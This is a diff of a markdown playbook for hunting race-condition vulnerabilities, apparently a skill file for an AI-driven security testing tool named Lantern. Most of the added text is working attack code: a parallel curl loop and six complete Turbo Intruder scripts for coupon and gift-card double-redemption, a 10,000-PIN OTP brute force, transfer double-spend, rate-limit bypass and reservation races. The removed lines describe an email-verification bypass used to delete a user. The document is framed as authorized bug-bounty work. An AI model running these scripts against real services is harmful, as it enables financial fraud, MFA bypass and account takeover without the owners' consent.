@@ -1,32 +1,52 @@
 ---
 name: hunt-race-condition
-description: Hunting skill for race condition vulnerabilities. Built from 12 public bug bounty reports including modern HTTP/2 single-packet attack cases (James Kettle DEF CON 2023 "Smashing the State Machine"; RyotaK / Flatt Security 10,000-request first-sequence-sync expansion 2024). Covers coupon double-redemption, gift-card double-spend, MFA-OTP-validate race, account-create race, faucet/crypto token double-mint, email-activation race, vote/upvote inflation, password-reset token race, rate-limit bypass via concurrent requests. Use when hunting race conditions, TOCTOU bugs, MFA-bypass-via-timing.
-sources: github, hackerone_public, portswigger_research, flatt_security
-report_count: 10
+description: "Hunt race conditions and TOCTOU across coupons, balances, invitations, and state changes."
+version: 1.1.0
+license: MIT
+platforms: [linux]
+metadata:
+  tags: [race-condition, hunt, redteam]
+  category: redteam
 ---
 
-## Firing a race — two primitives (tooling-agnostic)
+## Lantern Tool Mapping
 
-Winning a race needs requests that arrive in the *same* narrow window — sequential sends never
-work. Use a single-packet / synchronized-send tool: **Burp Repeater** "Send group in parallel"
-(HTTP/2 single-packet attack), **Turbo Intruder** (`engine=Engine.BURP2`, `gate` sync), or any
-client that can flush N requests simultaneously. Two shapes:
+This playbook is ported from `uphiago/recon-skills` (MIT) and adapted for
+Lantern. Use Lantern's native tools where they cover the step: `http_probe`,
+`dns_lookup`, `subdomain_enum`, `port_scan`, `tls_inspect`, `dir_bruteforce`,
+`waf_fingerprint`, `api_schema_scan`, `graphql_introspect`, `secret_scan`, and
+`code_run` (offline sandbox). External tools named below are optional; use them
+only when installed and allowlisted. Every request is checked by Lantern's scope
+and offensive-testing gates; this prose does not grant authorization.
 
-- **Identical-copies race** — fire N IDENTICAL copies of one request at once (limit-overrun:
-  double-spend a coupon/gift-card, exceed a one-per-user quota). Success = ≥2 of the N return 2xx.
-- **Different-requests race (partial construction)** — fire a LIST of DIFFERENT requests in one
-  synchronized window, repeated over several rounds. For register-then-confirm / TOCTOU races
-  where the object exists in a usable state mid-creation. Example (email-verification bypass —
-  register an arbitrary email, then confirm it through the construction window with a blank token):
-  ```
-  Request A:  POST /register   body: csrf=<csrf>&username=hacker&email=anything@exploit.net&password=pw
-  Request B:  GET  /confirm    params: token=   (empty)
-  Fire A and B together, repeat ~20 rounds.
-  ```
-  Get a fresh CSRF from `GET /register` first, then fire the batch. After it succeeds, log in as the
-  new account and perform the objective (e.g. a state-changing admin action such as deleting a user).
-  The blank-token confirm wins during the window where the user row exists but its verification
-  token isn't set yet.
+## When to Use
+
+- Hunting race conditions, TOCTOU bugs, MFA-bypass-via-timing.
+
+## Prerequisites
+
+- Explicit authorization, target boundaries, and rate limits for the target.
+- Tooling: `curl`.
+- A writable evidence directory: `export OUTPUT_DIR="${OUTPUT_DIR:-./output}" && mkdir -p "$OUTPUT_DIR"`.
+- For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.
+
+## How to Run
+
+```bash
+# Fire 15 simultaneous vote/redeem requests
+for i in $(seq 1 15); do
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}\n" \
+    -X POST "https://target.com/api/vote" \
+    -H "Cookie: session=YOUR_SESSION" \
+    -H "Content-Type: application/json" \
+    -d '{"report_id": "12345", "vote": "up"}' &
+done
+wait
+```
+
+## Procedure
+
+The phases below are the procedure. Keep each probe bounded (`--max-time`), record evidence beneath `OUTPUT_DIR`, and stop at the stop-conditions listed in Pitfalls.
 
 ## Crown Jewel Targets
 
@@ -139,7 +159,7 @@ def handleResponse(req, interesting):
 ```bash
 # Fire 15 simultaneous vote/redeem requests
 for i in $(seq 1 15); do
-  curl -s -o /dev/null -w "%{http_code}\n" \
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}\n" \
     -X POST "https://target.com/api/vote" \
     -H "Cookie: session=YOUR_SESSION" \
     -H "Content-Type: application/json" \
@@ -160,11 +180,11 @@ async def main():
     url = "https://target.com/redeem"
     payload = {"code": "GIFT50"}
     headers = {"Cookie": "session=XXXXX"}
-    
+
     async with aiohttp.ClientSession() as session:
         tasks = [race_request(session, url, payload, headers) for _ in range(20)]
         results = await asyncio.gather(*tasks)
-    
+
     for r in results:
         print(r[:100])  # print first 100 chars of each response
 
@@ -187,7 +207,7 @@ grep -rn "\.get(\|\.filter(" --include="*.py" | grep -v "select_for_update"
 ### HTTP/2 Single-Packet Check
 ```bash
 # Verify target supports HTTP/2 (prerequisite for single-packet attack)
-curl -sI --http2 https://target.com | grep -i "HTTP/2\|h2"
+curl --max-time 30 --connect-timeout 10 -sI --http2 https://target.com | grep -i "HTTP/2\|h2"
 ```
 
 ---
@@ -296,7 +316,7 @@ The following real, verified bug-bounty / coordinated-disclosure cases extend th
     - Root cause: non-atomic check-then-decrement on the credit balance object
     - Year: 2023 — **$5,000**, ~$600 platform fee loss per redemption
 
-8. **Reverb.com — Gift card multi-redemption** ([H1 #759247](https://hackerone.com/reports/759247))
+8. **marketplace.example.com — Gift card multi-redemption** ([H1 #759247](https://hackerone.com/reports/759247))
     - Subclass: coupon double-redemption (gift card)
     - Payload: capture `POST /gift_cards/redeem` → duplicate N× → fire parallel → balance credited N× from a single card
     - Root cause: gift-card consumption marker written after balance credit, no `SELECT…FOR UPDATE` around the redemption read
@@ -366,12 +386,12 @@ The race window equals the time between worker N's `SELECT ... FOR UPDATE` and w
 
 ### Wireshark validation
 
-To confirm your attack tool is genuinely producing one-packet sync (vs accidentally fragmenting):
+To confirm your attack tooling is genuinely producing one-packet sync (vs accidentally fragmenting):
 
 1. Capture the loopback or your egress interface during the attack: `sudo tcpdump -i lo0 -w race.pcap port 443` (or interface 0).
 2. Open in Wireshark, filter `tls and tcp.port == 443`.
 3. Find the TLS record containing the END_STREAM flush. It should contain **N H2 DATA frames with END_STREAM set, in one TLS record, in one TCP segment.**
-4. If you see N TLS records or N TCP segments, your tool is sequencing. The race window is your inter-segment gap — typically too wide.
+4. If you see N TLS records or N TCP segments, your tooling is sequencing. The race window is your inter-segment gap — typically too wide.
 
 The Turbo Intruder `engine=Engine.BURP2` implementation guarantees single-packet delivery on HTTP/2 targets when the request body fits in MTU. For larger bodies, see the "Race-window estimation" subsection below.
 
@@ -473,6 +493,273 @@ Implementation: [flatt.tech/research/posts/beyond-the-limit-...](https://flatt.t
 - `hunt-business-logic` — coupon / wallet / promo state-machine races where single-packet is the enabling primitive
 - Disclosed Report Citations above — citations #4, #11, #12 are the canonical single-packet exemplars (GitLab/Devise CVE-2022-4037, Flatt 10k-req PIN brute-force, nopCommerce CVE-2024-58248)
 
+## Turbo Intruder Full Templates — Complete Python Code
+
+Below are fully working Turbo Intruder `.py` templates for every major race-condition scenario.
+Each is a self-contained Burp Turbo Intruder extension script — save as `.py`, load in Turbo Intruder,
+and point at the target endpoint.
+
+### Template 1: Basic Single-Packet Race (Coupon / Vote / Redeem)
+
+```python
+# turbo_basic_race.py
+# Use against: coupon redemption, upvote/like, gift-card redeem, one-time actions
+# Strategy: Send N identical requests in a single HTTP/2 packet. If the endpoint
+# lacks atomic check-then-write, multiple succeed.
+#
+# Tune N: start at 20, increase to 50-100 if the server is fast (<10ms response).
+# If using HTTP/1.1 only, remove engine=Engine.BURP2 line.
+
+def queueRequests(target, wordlists):
+    engine = RequestEngine(
+        endpoint=target.endpoint,
+        concurrentConnections=1,           # Single TCP connection
+        requestsPerConnection=100,         # H2 stream limit
+        engine=Engine.BURP2,               # Single-packet engine (HTTP/2 only)
+        pipeline=False,
+    )
+    # Queue N identical requests, all gated
+    for i in range(30):
+        engine.queue(target.req, gate='race1')
+
+    # Release all final bytes in a single TCP write
+    engine.openGate('race1')
+    engine.complete(timeout=10)
+
+
+def handleResponse(req, interesting):
+    # Log all 200/201/202 responses — if count > expected_successes, race won
+    if req.status in ('200', '201', '202', '204'):
+        table.add(req)
+```
+
+### Template 2: Varying Payload per Request (PIN Brute Force / OTP Guess)
+
+```python
+# turbo_pin_bruteforce.py
+# Use against: PIN-based MFA, OTP validation, numeric codes, short tokens
+# Strategy: N concurrent guesses inside a single rate-limit window.
+# Requires: known target account, known PIN length (e.g., 6 digits).
+# Combine with Flatt first-sequence-sync for 10,000+ concurrent guesses.
+
+def queueRequests(target, wordlists):
+    engine = RequestEngine(
+        endpoint=target.endpoint,
+        concurrentConnections=1,
+        requestsPerConnection=200,
+        engine=Engine.BURP2,
+    )
+    # Generate all 4-digit PINs (0000-9999) — 10,000 candidates
+    # This would be split across multiple runs. For single-packet,
+    # test batches of ~50-100 at a time.
+    for pin in range(10000):
+        pin_str = f"{pin:04d}"
+        # Build request body with the PIN
+        body = target.req.replace(b'FUZZ', pin_str.encode())
+        engine.queue(body, gate='race1')
+
+    engine.openGate('race1')
+    engine.complete(timeout=30)
+
+
+def handleResponse(req, interesting):
+    # A non-403/non-rate-limited response signals a hit
+    if req.status != '403' and req.status != '429':
+        table.add(req)
+```
+
+### Template 3: Multi-Endpoint Race (Deposit + Withdraw / Transfer + Confirm)
+
+```python
+# turbo_multi_endpoint.py
+# Use against: wallet transfer (withdraw-to-A + deposit-to-B),
+#              balance-confirm race, double-spend across endpoints
+# Strategy: Race two different endpoints that share state (common in fintech).
+# Queue requests in alternating order so they arrive simultaneously.
+
+def queueRequests(target, wordlists):
+    engine = RequestEngine(
+        endpoint=target.endpoint,
+        concurrentConnections=1,
+        requestsPerConnection=100,
+        engine=Engine.BURP2,
+    )
+
+    # Request 1: withdraw from account A (requires target A's endpoint base)
+    # Request 2: deposit to account B
+    # Alternate so the server processes both in the same scheduler tick
+    transfer_req = b'POST /api/transfer HTTP/1.1\r\nHost: target.com\r\nContent-Type: application/json\r\n\r\n{\"from\": \"acc_A\", \"to\": \"acc_B\", \"amount\": 1000, \"nonce\": \"RACE_NONCE\"}'
+
+    confirm_req = b'POST /api/confirm-transfer HTTP/1.1\r\nHost: target.com\r\nContent-Type: application/json\r\n\r\n{\"transfer_id\": \"RACE_NONCE\", \"confirm\": true}'
+
+    # Queue interleaved
+    for i in range(15):
+        engine.queue(transfer_req.replace(b'RACE_NONCE', str(i).encode()), gate='race1')
+        engine.queue(confirm_req.replace(b'RACE_NONCE', str(i).encode()), gate='race2')
+
+    # Release both gates simultaneously
+    engine.openGate('race1')
+    engine.openGate('race2')
+    engine.complete(timeout=15)
+
+
+def handleResponse(req, interesting):
+    table.add(req)
+```
+
+### Template 4: Rate-Limit Bypass via Racing
+
+```python
+# turbo_rate_limit_bypass.py
+# Use against: endpoints with per-minute/per-second rate caps
+# Strategy: N concurrent requests from the same session/IP all pass
+# the rate-limit check before any increments the counter.
+
+def queueRequests(target, wordlists):
+    engine = RequestEngine(
+        endpoint=target.endpoint,
+        concurrentConnections=1,
+        requestsPerConnection=100,
+        engine=Engine.BURP2,
+    )
+
+    # Queue enough requests to exhaust the rate-limit window + extras
+    for i in range(100):
+        engine.queue(target.req, gate='race1')
+
+    engine.openGate('race1')
+    engine.complete(timeout=10)
+
+
+def handleResponse(req, interesting):
+    # Compare responses — if first N succeed then rate-limit kicks in,
+    # the race is partial. If ALL return 200, rate limiter is completely
+    # bypassed by the concurrent batch.
+    if req.status == '200':
+        table.add(req)
+    elif req.status == '429':
+        interesting = True  # Mark the rate-limit boundary
+        table.add(req)
+```
+
+### Template 5: Sequential Gate Race (Deferred Window / Multi-Step)
+
+```python
+# turbo_sequential_gates.py
+# Use against: Deferred race windows (action creates a temporary state
+# that must be raced before cleanup), multi-step flows
+# Strategy: Gate 1 opens N actions. Gate 2 opens M consuming actions.
+# Both fire in the same TCP write.
+
+def queueRequests(target, wordlists):
+    engine = RequestEngine(
+        endpoint=target.endpoint,
+        concurrentConnections=1,
+        requestsPerConnection=100,
+        engine=Engine.BURP2,
+    )
+
+    # Gate 1: Create the resource
+    create_req = b'POST /api/create-reservation HTTP/1.1\r\nHost: target.com\r\nContent-Type: application/json\r\n\r\n{\"item_id\": \"LIMITED_ITEM\", \"qty\": 1}'
+
+    # Gate 2: Claim the resource (must arrive before cleanup)
+    claim_req = b'POST /api/claim-reservation HTTP/1.1\r\nHost: target.com\r\nContent-Type: application/json\r\n\r\n{\"reservation_id\": \"RACE_ID\"}'
+
+    for i in range(20):
+        engine.queue(create_req, gate='race1')
+
+    for i in range(20):
+        engine.queue(claim_req, gate='race2')
+
+    # Both gates release simultaneously
+    engine.openGate('race1')
+    engine.openGate('race2')
+    engine.complete(timeout=15)
+
+
+def handleResponse(req, interesting):
+    table.add(req)
+```
+
+### Template 6: Race Window Measurement Probe
+
+```python
+# turbo_probe_window.py
+# Use BEFORE the actual exploit to estimate the race window size.
+# Measures response times for serial vs concurrent requests.
+
+def queueRequests(target, wordlists):
+    engine = RequestEngine(
+        endpoint=target.endpoint,
+        concurrentConnections=1,
+        requestsPerConnection=10,
+        engine=Engine.BURP2,
+    )
+
+    # Single request — baseline
+    engine.queue(target.req, label='baseline')
+
+    # 5 concurrent — test parallelism
+    for i in range(5):
+        engine.queue(target.req, label='race_test', gate='probe')
+
+    engine.openGate('probe')
+    engine.complete(timeout=10)
+
+
+def handleResponse(req, interesting):
+    table.add(req)
+    # After run: compare req.time on 'baseline' vs 'race_test' labels.
+    # If race_test times ≈ baseline, server parallelizes → good for race.
+    # If race_test times = baseline × count, server serializes → harder race.
+```
+
+### Usage instructions:
+1. Open Burp → Extensions → Turbo Intruder → send request to Turbo Intruder
+2. Replace the default script with any template above
+3. Adjust `N` (range upper bound) based on desired concurrency
+4. Set `engine=Engine.BURP2` for HTTP/2; remove it for HTTP/1.1 fallback
+5. Click "Attack" — observe results in table pane
+6. For PIN brute-force: generate all candidates offline, split into batches of ~50-100
+7. For Wireshark verification: `sudo tcpdump -i any -w race.pcap port 443` during attack run
+
+### Engine comparison:
+| Engine | Protocol | Race window | Use case |
+|--------|----------|-------------|----------|
+| `Engine.BURP2` | HTTP/2 | <1ms (single-packet) | Default — fastest, most reliable |
+| `Engine.HTTP2` | HTTP/2 | ~5-10ms (no last-byte sync) | When BURP2 unavailable |
+| `Engine.THREADED` | HTTP/1.1 | ~50-200ms | Fallback for non-H2 targets |
+| `Engine.LEGACY` | HTTP/1.1 | ~100-500ms | Legacy/blocking backends |
+
+### Combined Flatt first-sequence-sync approach (10,000+ requests):
+For PIN brute-force (10,000 candidates in <200ms):
+```python
+# Pseudocode — full implementation per Flatt Security research:
+# 1. Open N TCP connections (N = fragment count)
+# 2. Synchronize TCP SEQ numbers across all connections
+# 3. Queue M requests per connection (total = N × M = 10,000)
+# 4. Release all final bytes across ALL connections simultaneously
+#    using kernel-level TCP_COOKIE or IP_MTU_DISCOVER tricks
+# 5. Server receives all 10,000 in the same IP-processing window
+```
+See: https://flatt.tech/research/posts/beyond-the-limit-expanding-single-packet-race-condition-with-first-sequence-sync/
+
+---
+
+## Pitfalls
+- **Single-threaded testing** — race conditions require parallel requests. Curl alone can't demonstrate them reliably. Use Python `asyncio` or Burp Intruder with multiple threads.
+- **TOCTOU without state change** — time-of-check-time-of-use is theoretical without demonstrating the state changed between check and use.
+- **Race window too small** — if the window between check and use is microseconds, the race may be impractical. Measure the window before reporting.
+- **Limit-overrun race** — coupon/credit/withdrawal races are the highest-impact. Test with exact parallel requests, not just rapid sequential.
+
+---
+
+## Verification
+
+- Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.
+- Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.
+- Requests, responses, UTC timestamps, and tool versions are recorded beneath `${OUTPUT_DIR:-./output}` so a reviewer can reproduce the claim.
+
 ---
 
 ## Related Skills & Chains
@@ -483,3 +770,10 @@ Implementation: [flatt.tech/research/posts/beyond-the-limit-...](https://flatt.t
 - **`hunt-api-misconfig`** — Wallet/balance/credit endpoints without atomic UPDATE are double-spend candidates. Chain primitive: race + atomic-update missing → double-spend balance → withdraw N× user balance.
 - **`security-arsenal`** — Load the Turbo Intruder single-packet template, h2.cl smuggling for atomic submit, and `curl --next` parallel multi-request patterns.
 - **`triage-validation`** — Apply the Statistical-Sampling gate: a single anomalous response is noise; require 1 successful + N duplicate / over-quota / stale-state demonstrations with response screenshots before reporting.
+
+### Phase X — Connection Warming & DB Isolation
+
+Connection warming: establish TCP+TLS before starting the race; use `curl --parallel` for simultaneous sends.
+Last-byte sync: Turbo Intruder `engine=Engine.BURP2` for single-packet delivery on HTTP/2.
+Database isolation: READ COMMITTED allows phantom reads between SELECT and UPDATE — test with N simultaneous spend/withdraw requests.
+GraphQL parallel mutations via aliases: `mutation { a: redeem B: redeem c: redeem }` — bypasses sequential execution.
